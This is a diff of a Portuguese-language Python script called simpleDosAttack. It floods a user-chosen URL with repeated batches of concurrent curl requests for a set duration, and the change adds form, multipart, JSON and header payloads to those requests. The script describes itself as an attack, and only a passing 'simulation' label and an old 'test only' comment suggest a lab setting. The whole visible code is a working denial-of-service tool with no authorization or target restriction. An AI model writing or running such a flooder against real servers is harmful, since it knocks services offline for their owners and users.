@@ -2,55 +2,85 @@ import subprocess
 import time
 import os
 
-#lá em baixo fazer um wrapper
-#simpleDosAttack
-#apenas para teste(while true)
-#criar pull de threads onde essas x threads irão executam um X pull
-#passar tudo para uma função
-def setupEnviroment():
-    try:
-        with open("index.html", "w") as f:
-            f.write("<h1>Target Server</h1>")
-        print(f"[+] Ambiente Preparado (index criado).")
-    except Exception as e:
-        print(f"[-] Erro ao preparar ambiente: {e}")
+# def setupEnviroment():
+#     try:
+#         with open("index.html", "w") as f:
+#             f.write("<h1>Target Server</h1>")
+#         print(f"[+] Ambiente Preparado (index criado).")
+#     except Exception as e:
+#         print(f"[-] Erro ao preparar ambiente: {e}")
 
-def executeCurlRequest(url):
-    return subprocess.Popen(["curl", "-Is", "-o", "/dev/null", url],
+def executeCurlRequest(url, payloadType="none", data=None):
+    command =["curl", "-Is", "-o", "/dev/null", url]
+    payloadMap = {
+        "form": ["-d", data],
+        "multipart": ["-F", data],
+        "json": ["-H", "Content-Type: application/json", "-d", data],
+        "header": ["-H", data]
+    }
+
+    if payloadType in payloadMap and data:
+        command.extend(payloadMap[payloadType])
+
+    return subprocess.Popen(command,
                           stdout=subprocess.DEVNULL,
                           stderr=subprocess.DEVNULL)
 
-def runAttackBatch(attackFunction, url, count, delay):
+def getUserInputs():
+    urlTarget = input("Digite a URL alvo: ")
+    print("\nTipos de Payload: [1] None | [2] Form | [3] Multipart | [4] JSON | [5] Header")
+    choice = input("Escolha o tipo: ")
+    typeMap = {"1": "none", "2": "form", "3": "multipart", "4": "json", "5": "header"}
+    payloadType = typeMap.get(choice, "none")
+    
+    payloadData = None
+    if payloadType != "none":
+        payloadData = input(f"Digite os dados para {payloadType} (ex: user=admin ou {{\"key\":\"val\"}}): ")
+    try:
+        reqCount = int(input("Quantidade de requisições por ciclo: "))
+        waitTime = int(input("Intervalo entre ciclos (segundos): "))
+        totalDuration = int(input("Duração total do ataque (segundos): "))
+        return {
+            "url":urlTarget, 
+            "count": reqCount, 
+            "delay": waitTime, 
+            "duration": totalDuration,
+            "type": payloadType,
+            "data": payloadData
+        }
+    except ValueError:
+        return None
+    
+
+def runAttackBatch(attackFunction, url, count, delay, pType, pData):
     currentBatch = []
     for i in range(count):
-        process = attackFunction(url)
+        process = attackFunction(url, pType, pData)
         currentBatch.append(process)
     
-    print(f"[*] Batch de {count} requisições disparado. Aguardando {delay}s...")
+    print(f"[*] Batch de {pType} disparado contra {url}. Aguardando {delay}s...")
     time.sleep(delay)
     return currentBatch
 
 def simpleDosAttack():
-    urlTarget = input("Digite a URL alvo: ")
-    try:
-        reqCount = int(input("Quantidade de requisições por ciclo (X): "))
-        waitTime = int(input("Intervalo entre ciclos (segundos): "))
-        totalDuration = int(input("Duração total do ataque (segundos): "))
-    except ValueError:
-        print("[-] Erro: Quantidade e Tempo devem ser números inteiros.")
+    # setupEnviroment()
+    data = getUserInputs()
+    if not data:
         return
-
-    setupEnviroment()
     allProcesses = []
     startTime = time.time()
-    endTime = startTime + totalDuration
+    endTime = startTime + data['duration']
 
-    print(f"\n[!] Iniciando Simulação em: {urlTarget}")
-    print(f"[!] Após {totalDuration}s o ataque irá cessar")
+    print(f"\n[!] Iniciando Simulação em: {data['url']} por {data['duration']}s")
 
     try:
         while time.time() < endTime:
-            batch = runAttackBatch(executeCurlRequest, urlTarget, reqCount, waitTime)
+            batch = runAttackBatch(executeCurlRequest, 
+                                   data['url'], 
+                                   data['count'], 
+                                   data['delay'],
+                                   data['type'],
+                                   data['data'])
             allProcesses.extend(batch)
             allProcesses = [p for p in allProcesses if p.poll() is None]
             remaining = int(endTime - time.time())
